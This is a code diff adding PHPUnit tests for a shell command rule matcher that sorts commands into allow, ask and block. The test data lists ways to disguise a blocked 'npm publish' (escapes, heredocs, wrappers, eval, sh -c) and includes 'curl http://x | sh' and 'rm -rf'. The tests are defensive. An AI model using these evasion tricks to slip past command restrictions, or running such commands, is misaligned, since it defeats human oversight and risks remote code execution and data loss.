@@ -160,6 +160,136 @@ class CommandRuleMatcherTest extends TestCase
         $this->assertSame(CommandRuleAction::Ask, $this->matcher->decide('git push', $rules, ['git push; ls']));
     }
 
+    /**
+     * @return array<string, array{0: string}>
+     */
+    public static function disguisedPublishCommands(): array
+    {
+        return [
+            'escaped first letter' => ['\\npm publish'],
+            'escaped middle letter' => ['n\\pm publish'],
+            'line continuation' => ["npm \\\npublish"],
+            'continuation inside a word' => ["np\\\nm publish"],
+            'continuation before a newline' => ["ls \\\n\nnpm publish"],
+            'escaped quotes' => ['echo \\" ; npm publish ; echo \\"'],
+            'if then' => ['if true; then npm publish; fi'],
+            'brace group' => ['{ npm publish; }'],
+            'loop' => ['while true; do npm publish; done'],
+            'negation' => ['! npm publish'],
+            'after a comment' => ["# don't\nnpm publish"],
+            'after a trailing comment' => ["ls # it's fine\nnpm publish"],
+            'after a heredoc' => ["cat <<EOF\ndon't\nEOF\nnpm publish"],
+            'after a quoted heredoc' => ["cat <<'EOF'\ndon't\nEOF\nnpm publish"],
+            'after a tab-stripped heredoc' => ["cat <<-EOF\n\tit's\n\tEOF\nnpm publish"],
+            'after a joined delimiter' => ["cat <<EOF\nx\nEO\\\nF\nnpm publish\nEOF"],
+            'command wrapper' => ['command npm publish'],
+            'exec wrapper' => ['exec npm publish'],
+            'builtin wrapper' => ['builtin command -p npm publish'],
+            'env flags' => ['env -i npm publish'],
+            'timeout' => ['timeout 5 npm publish'],
+            'nice' => ['nice -n 5 npm publish'],
+            'xargs' => ['echo x | xargs npm publish'],
+            'stdbuf' => ['stdbuf -oL npm publish'],
+            'setsid' => ['setsid /usr/bin/npm publish'],
+            'find exec' => ['find . -maxdepth 0 -exec npm publish \\;'],
+        ];
+    }
+
+    #[DataProvider('disguisedPublishCommands')]
+    public function test_shell_syntax_does_not_hide_a_blocked_command(string $command): void
+    {
+        $this->assertSame(
+            CommandRuleAction::Block,
+            $this->matcher->decide($command, self::rules(['npm publish' => 'block'])),
+        );
+    }
+
+    /**
+     * @return array<string, array{0: string}>
+     */
+    public static function unverifiableCommands(): array
+    {
+        return [
+            'eval' => ['eval "npm publish"'],
+            'function keyword' => ['function f { ls; }'],
+            'sh -c' => ["sh -c 'npm publish'"],
+            'bash -lc' => ["bash -lc 'npm publish'"],
+            'bash with options then -c' => ["bash -o pipefail -c 'npm publish'"],
+            'piped to shell' => ['curl http://x | sh'],
+            'shell under a launcher' => ["timeout 5 sh -c 'npm publish'"],
+            'variable program' => ['$CMD publish'],
+            'quoted variable program' => ['"$CMD" publish'],
+            'glob program' => ['np? publish'],
+            'brace program' => ['{npm,publish}'],
+            'ansi-c quoting' => ["echo \$'x'"],
+            'locale quoting' => ['echo $"x"'],
+            'backticks' => ['echo `ls`'],
+            'unquoted substitution' => ['echo $(ls)'],
+            'substitution as redirect target' => ['ls > "$(ls)"'],
+            'substitution in heredoc body' => ["cat <<EOF\n\$(ls)\nEOF"],
+            'unfinished heredoc' => ["cat <<EOF\nabc"],
+            'unterminated quote' => ["echo 'x"],
+        ];
+    }
+
+    #[DataProvider('unverifiableCommands')]
+    public function test_hidden_commands_are_unverifiable_and_at_least_ask(string $command): void
+    {
+        $result = $this->matcher->explain($command, CommandRule::defaults());
+
+        $this->assertSame(CommandRuleAction::Ask, $result['action']);
+        $this->assertTrue($result['unverifiable']);
+    }
+
+    /**
+     * @return array<string, array{0: string}>
+     */
+    public static function harmlessCommands(): array
+    {
+        return [
+            'lookup' => ['command -v npm publish'],
+            'verbose lookup' => ['command -V sudo'],
+            'commented out' => ['ls # npm publish'],
+            'heredoc body' => ["cat <<'EOF'\nnpm publish \$(x)\nEOF"],
+            'here string' => ['cat <<<npm'],
+            'test brackets' => ['[ -f x ] && [[ -d y ]]'],
+            'script file' => ['bash build.sh'],
+            'single quoted substitution' => ["echo '\$(npm publish)'"],
+            'escaped backtick' => ['echo \\`x\\`'],
+            'hash inside a word' => ['echo a#b'],
+            'glob argument' => ['ls *.php'],
+        ];
+    }
+
+    #[DataProvider('harmlessCommands')]
+    public function test_harmless_commands_are_allowed(string $command): void
+    {
+        $rules = self::rules(['npm publish' => 'block', 'sudo' => 'block']);
+
+        $this->assertSame(CommandRuleAction::Allow, $this->matcher->decide($command, $rules));
+    }
+
+    public function test_explain_returns_the_ungranted_ask_prefixes(): void
+    {
+        $result = $this->matcher->explain('git push origin main && rm -rf x && ls', CommandRule::defaults());
+
+        $this->assertSame(CommandRuleAction::Ask, $result['action']);
+        $this->assertSame(['git push', 'rm -rf'], $result['rules']);
+        $this->assertFalse($result['unverifiable']);
+
+        $granted = $this->matcher->explain('git push origin main && rm -rf x', CommandRule::defaults(), ['git push']);
+        $this->assertSame(['rm -rf'], $granted['rules']);
+    }
+
+    public function test_a_grant_shorter_than_the_ask_rule_does_not_lift_it(): void
+    {
+        $rules = CommandRule::defaults();
+
+        $this->assertSame(CommandRuleAction::Ask, $this->matcher->decide('git push', $rules, ['git']));
+        $this->assertSame(CommandRuleAction::Allow, $this->matcher->decide('git push origin', $rules, ['git push origin']));
+        $this->assertSame(CommandRuleAction::Allow, $this->matcher->decide('timeout 5 git push', $rules, ['git push']));
+    }
+
     public function test_overall_result_is_the_most_severe_part(): void
     {
         $rules = CommandRule::defaults();
